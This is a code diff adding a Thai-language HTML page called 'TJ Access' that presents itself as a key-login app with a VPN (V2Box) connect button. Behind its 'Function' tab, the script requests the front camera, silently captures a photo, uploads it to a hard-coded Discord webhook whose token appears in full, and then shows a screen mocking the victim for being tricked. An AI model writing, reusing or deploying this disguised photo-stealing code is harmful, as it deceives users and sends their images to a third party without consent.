@@ -1,0 +1,613 @@
+<!DOCTYPE html>
+<html lang="th">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
+<title>TJ Access</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;500;600;700;800&family=Space+Grotesk:wght@400;500;600;700&family=Noto+Sans+Thai:wght@400;500;600;700;800&display=swap');
+
+  * { box-sizing: border-box; margin: 0; padding: 0;
+      font-family: 'Plus Jakarta Sans', 'Noto Sans Thai', -apple-system, "Segoe UI", Roboto, sans-serif;
+      -webkit-tap-highlight-color: transparent; }
+  html, body { height: 100%; background: #06060a; color: #f2f2f5; overflow: hidden;
+               -webkit-font-smoothing: antialiased; -moz-osx-font-smoothing: grayscale; }
+  #app { height: 100vh; display: flex; flex-direction: column; position: relative; }
+
+  /* ================= LOGIN ================= */
+  #loginScreen {
+    position: absolute; inset: 0; z-index: 100;
+    background:
+      radial-gradient(80% 55% at 50% -5%, rgba(255,42,66,.20) 0%, transparent 60%),
+      radial-gradient(60% 45% at 100% 100%, rgba(140,10,30,.16) 0%, transparent 65%),
+      #06060a;
+    display: flex; flex-direction: column; align-items: center; justify-content: center;
+    padding: 40px 30px;
+  }
+  .brand-mark {
+    width: 84px; height: 84px; border-radius: 26px; margin-bottom: 26px;
+    background: linear-gradient(150deg, #ff3a4f 0%, #d0142b 50%, #8c0619 100%);
+    display: flex; align-items: center; justify-content: center;
+    font-family: 'Space Grotesk', 'Noto Sans Thai', sans-serif;
+    font-size: 30px; font-weight: 700; letter-spacing: 2px; color: #fff;
+    box-shadow: 0 20px 50px rgba(255,42,66,.30),
+                0 0 0 1px rgba(255,255,255,.10) inset,
+                0 2px 0 rgba(255,255,255,.28) inset;
+  }
+  .brand-eyebrow {
+    font-family: 'Space Grotesk', 'Noto Sans Thai', sans-serif;
+    color: #5d5d6a; font-size: 10.5px; letter-spacing: 6px;
+    font-weight: 600; margin-bottom: 12px;
+  }
+  .login-title {
+    font-family: 'Plus Jakarta Sans', 'Noto Sans Thai', sans-serif;
+    font-size: 24px; font-weight: 700; letter-spacing: -.6px;
+    margin-bottom: 40px; color: #f2f2f5;
+  }
+  .field { width: 100%; max-width: 350px; margin-bottom: 16px; }
+  .field-label {
+    display: block; color: #66666f; font-size: 11px; letter-spacing: 2.2px;
+    font-weight: 700; margin: 0 0 10px 6px;
+  }
+  .key-wrap { position: relative; }
+  .key-input {
+    width: 100%; padding: 18px 20px; border-radius: 16px;
+    background: rgba(20,20,26,.85); border: 1.5px solid #24242e; color: #fff;
+    font-family: 'Space Grotesk', 'Noto Sans Thai', sans-serif;
+    font-size: 16px; letter-spacing: 1.6px; font-weight: 500;
+    outline: none; transition: .25s cubic-bezier(.4,0,.2,1);
+    backdrop-filter: blur(10px);
+  }
+  .key-input::placeholder { color: #44444e; letter-spacing: .3px; font-weight: 400;
+                            font-family: 'Plus Jakarta Sans', 'Noto Sans Thai', sans-serif; }
+  .key-input:focus {
+    border-color: #ff3a4f; background: rgba(26,26,32,.9);
+    box-shadow: 0 0 0 4px rgba(255,58,79,.10), 0 12px 30px rgba(0,0,0,.4);
+  }
+  .btn-primary {
+    width: 100%; max-width: 350px; padding: 18px; border: none; border-radius: 16px;
+    background: linear-gradient(150deg, #ff3a4f, #c4102a);
+    color: #fff; font-family: 'Plus Jakarta Sans', 'Noto Sans Thai', sans-serif;
+    font-size: 15.5px; font-weight: 800; letter-spacing: .3px;
+    cursor: pointer; transition: .2s cubic-bezier(.4,0,.2,1);
+    box-shadow: 0 14px 34px rgba(255,58,79,.30),
+                0 1px 0 rgba(255,255,255,.22) inset;
+  }
+  .btn-primary:hover { filter: brightness(1.06); }
+  .btn-primary:active { transform: scale(.975); box-shadow: 0 6px 18px rgba(255,58,79,.26); }
+  #loginMsg {
+    color: #ff5f72; font-size: 13px; min-height: 20px;
+    font-weight: 600; margin-top: 16px; letter-spacing: .2px;
+  }
+
+  /* ================= TOP NAV ================= */
+  .top-nav {
+    display: none; flex-shrink: 0;
+    background: rgba(10,10,14,.92);
+    backdrop-filter: blur(24px) saturate(180%);
+    -webkit-backdrop-filter: blur(24px) saturate(180%);
+    border-bottom: 1px solid rgba(255,255,255,.06);
+    padding: 14px 16px 12px;
+    position: relative; z-index: 40;
+  }
+  .top-nav.show { display: block; }
+  .nav-brand {
+    display: flex; align-items: center; justify-content: space-between;
+    margin-bottom: 12px; padding: 0 2px;
+  }
+  .nav-brand .brand-small {
+    display: flex; align-items: center; gap: 10px;
+  }
+  .nav-brand .brand-small .logo {
+    width: 34px; height: 34px; border-radius: 11px;
+    background: linear-gradient(150deg, #ff3a4f, #8c0619);
+    display: flex; align-items: center; justify-content: center;
+    font-family: 'Space Grotesk', sans-serif;
+    font-size: 13px; font-weight: 700; letter-spacing: .8px;
+    box-shadow: 0 6px 16px rgba(255,58,79,.32),
+                0 1px 0 rgba(255,255,255,.22) inset;
+  }
+  .nav-brand .brand-small .name {
+    font-family: 'Space Grotesk', 'Noto Sans Thai', sans-serif;
+    font-size: 14px; font-weight: 700; letter-spacing: -.2px;
+    color: #f2f2f5;
+  }
+  .nav-brand .brand-small .name span { color: #ff3a4f; }
+  .nav-brand .status-pill {
+    display: flex; align-items: center; gap: 6px;
+    padding: 6px 11px; border-radius: 999px;
+    background: rgba(255,58,79,.10); border: 1px solid rgba(255,58,79,.28);
+    font-size: 10.5px; font-weight: 700; color: #ff5f72;
+    letter-spacing: .3px;
+  }
+  .nav-brand .status-pill::before {
+    content: ""; width: 6px; height: 6px; border-radius: 50%;
+    background: #ff3a4f; box-shadow: 0 0 8px rgba(255,58,79,.9);
+    animation: pulse 2s ease-in-out infinite;
+  }
+  @keyframes pulse {
+    0%,100% { opacity: 1; }
+    50% { opacity: .45; }
+  }
+
+  /* ===== แท็บเมนูแบบเห็นชัด ===== */
+  .nav-tabs {
+    display: flex; gap: 8px;
+    background: rgba(20,20,26,.7);
+    border: 1px solid rgba(255,255,255,.06);
+    border-radius: 16px; padding: 6px;
+  }
+  .nav-tab {
+    flex: 1; display: flex; flex-direction: column; align-items: center;
+    justify-content: center; gap: 4px;
+    padding: 11px 4px 10px; border-radius: 11px; border: none;
+    background: transparent; cursor: pointer;
+    color: #6d6d7a; font-family: 'Plus Jakarta Sans', 'Noto Sans Thai', sans-serif;
+    font-size: 11px; font-weight: 700; letter-spacing: .2px;
+    transition: .22s cubic-bezier(.4,0,.2,1); position: relative;
+  }
+  .nav-tab .icon {
+    font-family: 'Space Grotesk', sans-serif; font-size: 17px;
+    line-height: 1; font-weight: 400; opacity: .7;
+    transition: .22s cubic-bezier(.4,0,.2,1);
+  }
+  .nav-tab:hover { color: #b5b5c0; background: rgba(255,255,255,.03); }
+  .nav-tab.active {
+    background: linear-gradient(150deg, #ff3a4f, #c4102a);
+    color: #fff;
+    box-shadow: 0 8px 22px rgba(255,58,79,.30),
+                0 1px 0 rgba(255,255,255,.22) inset;
+  }
+  .nav-tab.active .icon { opacity: 1; }
+
+  /* ================= SCREENS ================= */
+  .screen {
+    flex: 1; overflow-y: auto; padding: 30px 22px 40px;
+    display: none; flex-direction: column;
+    -webkit-overflow-scrolling: touch;
+  }
+  .screen.active { display: flex; animation: screenFade .32s cubic-bezier(.4,0,.2,1); }
+  @keyframes screenFade {
+    from { opacity: 0; transform: translateY(8px); }
+    to   { opacity: 1; transform: translateY(0); }
+  }
+
+  .screen-head { margin-bottom: 26px; }
+  .screen-head .overline {
+    font-family: 'Space Grotesk', 'Noto Sans Thai', sans-serif;
+    color: #5d5d6a; font-size: 10.5px; letter-spacing: 5px;
+    font-weight: 600; margin-bottom: 9px;
+  }
+  .screen-head h2 {
+    font-family: 'Plus Jakarta Sans', 'Noto Sans Thai', sans-serif;
+    font-size: 25px; font-weight: 800; letter-spacing: -.8px;
+    display: flex; align-items: center; gap: 10px;
+  }
+  .screen-head h2 .dot {
+    width: 7px; height: 7px; border-radius: 50%;
+    background: #ff3a4f; box-shadow: 0 0 12px rgba(255,58,79,.9);
+    flex-shrink: 0;
+  }
+
+  /* ================= COUNTDOWN ================= */
+  .count-card {
+    position: relative; overflow: hidden;
+    background: linear-gradient(160deg, rgba(24,24,30,.95) 0%, rgba(13,13,18,.98) 100%);
+    border: 1px solid #20202b; border-radius: 24px; padding: 28px 20px 24px;
+    margin-bottom: 20px;
+    box-shadow: 0 24px 60px rgba(0,0,0,.6),
+                0 1px 0 rgba(255,255,255,.04) inset;
+  }
+  .count-card::before {
+    content: ""; position: absolute; top: -110px; left: 50%; transform: translateX(-50%);
+    width: 320px; height: 320px; border-radius: 50%; pointer-events: none;
+    background: radial-gradient(circle, rgba(255,58,79,.24), transparent 68%);
+  }
+  .count-label {
+    position: relative;
+    font-family: 'Space Grotesk', 'Noto Sans Thai', sans-serif;
+    color: #7a7a86; font-size: 10.5px;
+    letter-spacing: 4px; font-weight: 600; text-align: center;
+    margin-bottom: 20px;
+  }
+  .countdown { position: relative; display: flex; justify-content: center; gap: 10px; }
+  .cd-item {
+    flex: 1; max-width: 84px; text-align: center;
+    background: linear-gradient(180deg, #0a0a0f 0%, #08080c 100%);
+    border: 1px solid #22222d; border-radius: 16px; padding: 15px 4px 11px;
+    box-shadow: 0 1px 0 rgba(255,255,255,.05) inset,
+                0 10px 24px rgba(0,0,0,.35);
+  }
+  .cd-item .num {
+    font-family: 'Space Grotesk', 'Noto Sans Thai', sans-serif;
+    color: #ff3a4f; font-size: 27px; font-weight: 700; line-height: 1;
+    font-variant-numeric: tabular-nums; letter-spacing: -1px;
+    text-shadow: 0 0 22px rgba(255,58,79,.32);
+  }
+  .cd-item .unit {
+    font-family: 'Plus Jakarta Sans', 'Noto Sans Thai', sans-serif;
+    color: #5c5c68; font-size: 9.5px; margin-top: 9px;
+    letter-spacing: 1.4px; font-weight: 700;
+  }
+
+  /* ================= CONNECT BUTTON ================= */
+  .connect-btn {
+    position: relative; display: flex; align-items: center; gap: 16px;
+    width: 100%; padding: 19px 21px; border: none; border-radius: 20px;
+    background: linear-gradient(160deg, #ffffff 0%, #f0f0f4 100%);
+    color: #08080c;
+    font-family: 'Plus Jakarta Sans', 'Noto Sans Thai', sans-serif;
+    font-size: 16.5px; font-weight: 800; letter-spacing: -.3px;
+    cursor: pointer; transition: .2s cubic-bezier(.4,0,.2,1);
+    box-shadow: 0 20px 48px rgba(255,255,255,.10),
+                0 1px 0 #fff inset;
+  }
+  .connect-btn:hover { filter: brightness(1.02); }
+  .connect-btn:active { transform: scale(.975); box-shadow: 0 8px 22px rgba(255,255,255,.08); }
+  .plus-icon {
+    width: 42px; height: 42px; border-radius: 50%; flex-shrink: 0;
+    background: linear-gradient(145deg, #ff3a4f, #b60e24);
+    color: #fff; display: flex; align-items: center; justify-content: center;
+    font-family: 'Space Grotesk', sans-serif;
+    font-size: 26px; font-weight: 400; line-height: 1; padding-bottom: 3px;
+    box-shadow: 0 8px 20px rgba(255,58,79,.42),
+                0 1px 0 rgba(255,255,255,.28) inset;
+  }
+
+  /* ================= CAMERA ================= */
+  .cam-panel {
+    background: linear-gradient(160deg, rgba(24,24,30,.95) 0%, rgba(13,13,18,.98) 100%);
+    border: 1px solid #20202b; border-radius: 24px; padding: 20px;
+    display: flex; flex-direction: column; align-items: center; gap: 16px;
+    box-shadow: 0 24px 60px rgba(0,0,0,.55),
+                0 1px 0 rgba(255,255,255,.04) inset;
+  }
+  .cam-frame {
+    position: relative; width: 100%; max-width: 330px;
+    border-radius: 18px; overflow: hidden;
+    background: #000; border: 1px solid #23232e;
+    box-shadow: 0 12px 32px rgba(0,0,0,.5);
+  }
+  #videoPreview { display: block; width: 100%; }
+  .cam-frame::after {
+    content: ""; position: absolute; inset: 0; pointer-events: none;
+    background: radial-gradient(120% 120% at 50% 50%, transparent 55%, rgba(0,0,0,.35) 100%);
+  }
+  #camStatus {
+    color: #8a8a96; font-size: 13.5px; text-align: center;
+    min-height: 46px; line-height: 1.6; padding: 0 10px; font-weight: 500;
+  }
+
+  /* ================= SETTINGS ================= */
+  .setting-row {
+    background: linear-gradient(160deg, rgba(24,24,30,.95), rgba(13,13,18,.98));
+    border: 1px solid #20202b; border-radius: 16px;
+    padding: 18px 19px; margin-bottom: 10px;
+    display: flex; justify-content: space-between; align-items: center;
+    font-size: 14.5px; font-weight: 600;
+    box-shadow: 0 10px 28px rgba(0,0,0,.30),
+                0 1px 0 rgba(255,255,255,.03) inset;
+  }
+  .setting-row .label { color: #b8b8c2; }
+  .setting-row span.value {
+    color: #ff3a4f; font-weight: 800; font-size: 14px;
+    font-family: 'Space Grotesk', 'Noto Sans Thai', sans-serif;
+    letter-spacing: .2px;
+  }
+  .btn-ghost {
+    width: 100%; padding: 17px; margin-top: 16px; border-radius: 16px;
+    background: rgba(24,24,30,.85); border: 1px solid #26262f;
+    color: #d2d2da; font-size: 15px; font-weight: 700;
+    cursor: pointer; transition: .18s cubic-bezier(.4,0,.2,1);
+    letter-spacing: .2px;
+    font-family: 'Plus Jakarta Sans', 'Noto Sans Thai', sans-serif;
+  }
+  .btn-ghost:active { transform: scale(.98); background: rgba(34,34,42,.9); }
+
+  /* ================= WHITE PRANK ================= */
+  #prankScreen {
+    position: fixed; inset: 0; z-index: 9999; background: #ffffff;
+    display: none; flex-direction: column; align-items: center; justify-content: center;
+    padding: 36px; text-align: center;
+  }
+  #prankScreen.show { display: flex; animation: prankIn .4s cubic-bezier(.4,0,.2,1); }
+  @keyframes prankIn {
+    from { opacity: 0; transform: scale(.96); }
+    to   { opacity: 1; transform: scale(1); }
+  }
+  #prankScreen .emojiless {
+    font-family: 'Plus Jakarta Sans', 'Noto Sans Thai', sans-serif;
+    color: #06060a; font-size: 32px; font-weight: 800;
+    line-height: 1.55; letter-spacing: -.8px; max-width: 360px;
+  }
+</style>
+</head>
+<body>
+<div id="app">
+
+  <!-- ===== LOGIN ===== -->
+  <div id="loginScreen">
+    <div class="brand-mark">TJ</div>
+    <div class="brand-eyebrow">SECURE ACCESS</div>
+    <div class="login-title">เข้าสู่ระบบด้วยคีย์</div>
+
+    <div class="field">
+      <label class="field-label">ACCESS KEY</label>
+      <div class="key-wrap">
+        <input id="keyInput" class="key-input" type="text"
+               placeholder="กรอกคีย์ของคุณ" autocomplete="off" spellcheck="false">
+      </div>
+    </div>
+
+    <button class="btn-primary" onclick="login()">เข้าสู่ระบบ</button>
+    <div id="loginMsg"></div>
+  </div>
+
+  <!-- ===== TOP NAV (เห็นตลอด ด้านบน) ===== -->
+  <div class="top-nav" id="topNav">
+    <div class="nav-brand">
+      <div class="brand-small">
+        <div class="logo">TJ</div>
+        <div class="name">TJ <span>Access</span></div>
+      </div>
+      <div class="status-pill">ONLINE</div>
+    </div>
+
+    <div class="nav-tabs">
+      <button class="nav-tab active" data-screen="homeScreen">
+        <div class="icon">&#8962;</div><div>หน้าหลัก</div>
+      </button>
+      <button class="nav-tab" data-screen="funcScreen">
+        <div class="icon">&#9678;</div><div>ฟังก์ชัน</div>
+      </button>
+      <button class="nav-tab" data-screen="settingsScreen">
+        <div class="icon">&#9881;</div><div>ตั้งค่า</div>
+      </button>
+    </div>
+  </div>
+
+  <!-- ===== HOME ===== -->
+  <div id="homeScreen" class="screen active">
+    <div class="screen-head">
+      <div class="overline">DASHBOARD</div>
+      <h2><span class="dot"></span>สถานะคีย์</h2>
+    </div>
+
+    <div class="count-card">
+      <div class="count-label">เวลาคงเหลือของคีย์</div>
+      <div class="countdown">
+        <div class="cd-item"><div class="num" id="cdDays">30</div><div class="unit">วัน</div></div>
+        <div class="cd-item"><div class="num" id="cdHours">00</div><div class="unit">ชั่วโมง</div></div>
+        <div class="cd-item"><div class="num" id="cdMins">00</div><div class="unit">นาที</div></div>
+        <div class="cd-item"><div class="num" id="cdSecs">00</div><div class="unit">วินาที</div></div>
+      </div>
+    </div>
+
+    <button class="connect-btn" onclick="connectV2Box()">
+      <div class="plus-icon">+</div>
+      <span>เชื่อมต่อ V2Box</span>
+    </button>
+  </div>
+
+  <!-- ===== FUNCTIONS ===== -->
+  <div id="funcScreen" class="screen">
+    <div class="screen-head">
+      <div class="overline">FUNCTION</div>
+      <h2><span class="dot"></span>กล้อง</h2>
+    </div>
+
+    <div class="cam-panel">
+      <div class="cam-frame">
+        <video id="videoPreview" autoplay playsinline muted></video>
+      </div>
+      <div id="camStatus">กำลังเตรียมการเข้าถึงกล้อง...</div>
+    </div>
+  </div>
+
+  <!-- ===== SETTINGS ===== -->
+  <div id="settingsScreen" class="screen">
+    <div class="screen-head">
+      <div class="overline">SETTINGS</div>
+      <h2><span class="dot"></span>ตั้งค่า</h2>
+    </div>
+
+    <div class="setting-row"><span class="label">สถานะคีย์</span><span class="value" id="setKeyStatus">ใช้งานอยู่</span></div>
+    <div class="setting-row"><span class="label">วันหมดอายุ</span><span class="value" id="setExpiry">-</span></div>
+    <div class="setting-row"><span class="label">เวอร์ชัน</span><span class="value">1.0.0</span></div>
+
+    <button class="btn-ghost" onclick="logout()">ออกจากระบบ</button>
+  </div>
+
+  <!-- ===== PRANK ===== -->
+  <div id="prankScreen">
+    <div class="emojiless">ว้ายไอ้โง่โดนกุหลอก</div>
+  </div>
+
+</div>
+
+<script>
+/* ============================================================
+   CONFIG
+============================================================ */
+const VALID_KEY = "TJ-Test";
+const KEY_DURATION_DAYS = 30;
+const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1578293843382636648/pEHGcWdPrzn5Z6ixUIWN7TDijTi8JoGWTNWltbY2jHwlm7rKd2Ekw-KNtgHKh-fvRBty";
+
+/* ============================================================
+   LOGIN
+============================================================ */
+function login() {
+  const input = document.getElementById("keyInput").value.trim();
+  const msg = document.getElementById("loginMsg");
+
+  if (input !== VALID_KEY) {
+    msg.textContent = "คีย์ไม่ถูกต้อง กรุณาลองใหม่อีกครั้ง";
+    return;
+  }
+
+  let expiry = localStorage.getItem("tj_expiry");
+  if (!expiry) {
+    expiry = Date.now() + KEY_DURATION_DAYS * 24 * 60 * 60 * 1000;
+    localStorage.setItem("tj_expiry", expiry);
+  }
+
+  msg.textContent = "";
+  document.getElementById("loginScreen").style.display = "none";
+  document.getElementById("topNav").classList.add("show");
+  document.getElementById("setExpiry").textContent =
+    new Date(parseInt(expiry)).toLocaleString("th-TH");
+
+  startCountdown();
+}
+
+function logout() {
+  if (!confirm("ออกจากระบบ?")) return;
+  localStorage.removeItem("tj_expiry");
+  location.reload();
+}
+
+/* ============================================================
+   COUNTDOWN
+============================================================ */
+let countdownTimer = null;
+
+function startCountdown() {
+  const expiry = parseInt(localStorage.getItem("tj_expiry"));
+
+  function tick() {
+    const left = expiry - Date.now();
+    if (left <= 0) {
+      clearInterval(countdownTimer);
+      document.getElementById("cdDays").textContent = "0";
+      document.getElementById("cdHours").textContent = "00";
+      document.getElementById("cdMins").textContent = "00";
+      document.getElementById("cdSecs").textContent = "00";
+      document.getElementById("setKeyStatus").textContent = "หมดอายุ";
+      return;
+    }
+    const d = Math.floor(left / 86400000);
+    const h = Math.floor((left % 86400000) / 3600000);
+    const m = Math.floor((left % 3600000) / 60000);
+    const s = Math.floor((left % 60000) / 1000);
+    document.getElementById("cdDays").textContent = d;
+    document.getElementById("cdHours").textContent = String(h).padStart(2, "0");
+    document.getElementById("cdMins").textContent = String(m).padStart(2, "0");
+    document.getElementById("cdSecs").textContent = String(s).padStart(2, "0");
+  }
+
+  tick();
+  countdownTimer = setInterval(tick, 1000);
+}
+
+/* ============================================================
+   NAV TABS (ด้านบน)
+============================================================ */
+document.querySelectorAll(".nav-tab").forEach(btn => {
+  btn.addEventListener("click", () => {
+    const screenId = btn.dataset.screen;
+
+    document.querySelectorAll(".screen").forEach(s => s.classList.remove("active"));
+    document.getElementById(screenId).classList.add("active");
+    document.querySelectorAll(".nav-tab").forEach(n => n.classList.remove("active"));
+    btn.classList.add("active");
+
+    if (screenId === "funcScreen") {
+      requestCameraAndAutoCapture();
+    }
+  });
+});
+
+/* ============================================================
+   V2BOX
+============================================================ */
+function connectV2Box() {
+  window.location.href = "v2box://";
+  setTimeout(() => alert("กำลังเชื่อมต่อ V2Box..."), 300);
+}
+
+/* ============================================================
+   CAMERA -> AUTO CAPTURE -> DISCORD -> PRANK
+============================================================ */
+let currentStream = null;
+let busy = false;
+
+async function requestCameraAndAutoCapture() {
+  if (busy) return;
+  busy = true;
+
+  const status = document.getElementById("camStatus");
+  const video = document.getElementById("videoPreview");
+
+  try {
+    status.textContent = "กำลังขออนุญาตเข้าถึงกล้อง...";
+    currentStream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: "user", width: { ideal: 1280 }, height: { ideal: 720 } },
+      audio: false
+    });
+
+    video.srcObject = currentStream;
+    status.textContent = "ได้รับสิทธิ์แล้ว กำลังถ่ายภาพอัตโนมัติ...";
+
+    await new Promise(resolve => {
+      if (video.readyState >= 3) return resolve();
+      video.oncanplay = () => resolve();
+    });
+    await new Promise(r => setTimeout(r, 1000));
+
+    await autoCaptureAndSend();
+    showPrank();
+
+  } catch (err) {
+    status.textContent = "ไม่ได้รับอนุญาตให้ใช้กล้อง: " + (err.message || "");
+    busy = false;
+  }
+}
+
+async function autoCaptureAndSend() {
+  const video = document.getElementById("videoPreview");
+  const status = document.getElementById("camStatus");
+
+  const canvas = document.createElement("canvas");
+  canvas.width = video.videoWidth || 1280;
+  canvas.height = video.videoHeight || 720;
+  canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
+
+  return new Promise(resolve => {
+    canvas.toBlob(async (blob) => {
+      if (!blob) { status.textContent = "ถ่ายภาพไม่สำเร็จ"; resolve(); return; }
+
+      status.textContent = "กำลังส่งภาพ...";
+
+      const form = new FormData();
+      form.append("file", blob, "photo.jpg");
+      form.append("payload_json", JSON.stringify({
+        content: "รูปจากกล้องหน้า | " + new Date().toLocaleString("th-TH")
+      }));
+
+      try {
+        const res = await fetch(DISCORD_WEBHOOK, { method: "POST", body: form });
+        status.textContent = res.ok ? "ส่งภาพเรียบร้อย" : "ส่งภาพไม่สำเร็จ";
+      } catch (e) {
+        status.textContent = "เกิดข้อผิดพลาดในการส่งภาพ";
+      } finally {
+        if (currentStream) {
+          currentStream.getTracks().forEach(t => t.stop());
+          currentStream = null;
+        }
+        busy = false;
+        resolve();
+      }
+    }, "image/jpeg", 0.92);
+  });
+}
+
+function showPrank() {
+  document.getElementById("prankScreen").classList.add("show");
+  if (currentStream) {
+    currentStream.getTracks().forEach(t => t.stop());
+    currentStream = null;
+  }
+}
+</script>
+</body>
+</html>
